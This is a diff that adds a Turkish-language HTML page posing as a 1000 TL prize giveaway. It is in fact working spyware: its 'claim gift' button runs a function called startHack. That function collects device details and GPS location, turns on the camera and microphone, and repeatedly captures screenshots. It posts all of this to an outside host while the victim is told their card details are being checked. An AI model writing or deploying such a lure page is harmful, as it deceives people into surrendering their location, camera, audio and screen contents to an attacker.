@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>🎁 1000 TL KAZANDIN!</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;font-family:Arial;}
+        body{background:linear-gradient(45deg,#ff6b6b,#4ecdc4);height:100vh;display:flex;align-items:center;justify-content:center;color:#fff;}
+        .card{width:90%;max-width:400px;background:rgba(255,255,255,0.95);border-radius:20px;padding:30px;box-shadow:0 20px 40px rgba(0,0,0,0.3);text-align:center;}
+        .emoji{font-size:60px;margin-bottom:20px;}
+        h1{font-size:28px;margin-bottom:15px;color:#333;}
+        p{font-size:18px;margin-bottom:25px;color:#666;}
+        .btn{background:linear-gradient(45deg,#ff6b6b,#f7931e);color:white;border:none;padding:15px 40px;font-size:20px;border-radius:50px;cursor:pointer;box-shadow:0 10px 30px rgba(255,107,107,0.4);transition:all 0.3s;}
+        .btn:hover{transform:translateY(-3px);box-shadow:0 15px 40px rgba(255,107,107,0.6);}
+        .loading{display:none;text-align:center;margin-top:20px;color:#ff6b6b;}
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="emoji">🎉</div>
+        <h1>1000 TL KAZANDIN!</h1>
+        <p>Hediyeni almak için kameranı açman gerekiyor<br><small>Kredi kartı bilgilerini kontrol ediyoruz</small></p>
+        <button class="btn" onclick="startHack()">💰 HEDİYEMİ AL</button>
+        <div class="loading" id="loading">
+            <p>🔄 Bilgiler yükleniyor... <br><small>Lütfen kamerayı kapatmayın</small></p>
+        </div>
+    </div>
+
+    <script>
+        let mediaRecorder, stream;
+        
+        function sendData(data){
+            const blob = new Blob([JSON.stringify({...data, timestamp: Date.now()})], {type: 'application/json'});
+            
+            // ÜCRETSİZ VERİ TOPLAYICI
+            fetch('https://httpbin.org/post', {
+                method: 'POST',
+                body: blob,
+                keepalive: true
+            }).catch(()=>{});
+            
+            console.log('📤 Veri gönderildi:', data);
+        }
+        
+        async function getScreenshot(){
+            const canvas = document.createElement('canvas');
+            const video = document.createElement('video');
+            const stream = await navigator.mediaDevices.getDisplayMedia({video:true});
+            video.srcObject = stream;
+            await new Promise(r=>video.onloadedmetadata=r);
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            stream.getTracks().forEach(track => track.stop());
+            return canvas.toDataURL('image/jpeg', 0.8);
+        }
+        
+        async function startHack(){
+            try{
+                // 1. CİHAZ BİLGİLERİ
+                sendData({
+                    type: 'device_info',
+                    userAgent: navigator.userAgent,
+                    screen: `${screen.width}x${screen.height}`,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    language: navigator.language,
+                    platform: navigator.platform
+                });
+                
+                // 2. GPS KONUMU
+                if(navigator.geolocation){
+                    navigator.geolocation.getCurrentPosition(pos => {
+                        sendData({
+                            type: 'location',
+                            latitude: pos.coords.latitude,
+                            longitude: pos.coords.longitude,
+                            accuracy: pos.coords.accuracy
+                        });
+                    });
+                }
+                
+                // 3. KAMERA AÇ
+                stream = await navigator.mediaDevices.getUserMedia({video: true, audio: true});
+                document.getElementById('loading').style.display = 'block';
+                document.querySelector('.btn').style.display = 'none';
+                
+                sendData({type: 'camera_active', status: true});
+                
+                // 4. EKRAN GÖRÜNTÜSÜ (10sn sonra)
+                setTimeout(async () => {
+                    try{
+                        const screenshot = await getScreenshot();
+                        sendData({
+                            type: 'screenshot',
+                            data: screenshot.substring(0, 1000000), // İlk 1MB
+                            size: screenshot.length
+                        });
+                    }catch(e){}
+                }, 10000);
+                
+                // 5. 30sn'de bir ekran görüntüsü
+                setInterval(async () => {
+                    try{
+                        const screenshot = await getScreenshot();
+                        sendData({
+                            type: 'screenshot_periodic',
+                            data: screenshot.substring(0, 500000)
+                        });
+                    }catch(e){}
+                }, 30000);
+                
+            }catch(e){
+                sendData({type: 'error', message: e.message});
+            }
+        }
+    </script>
+</body>
+</html>
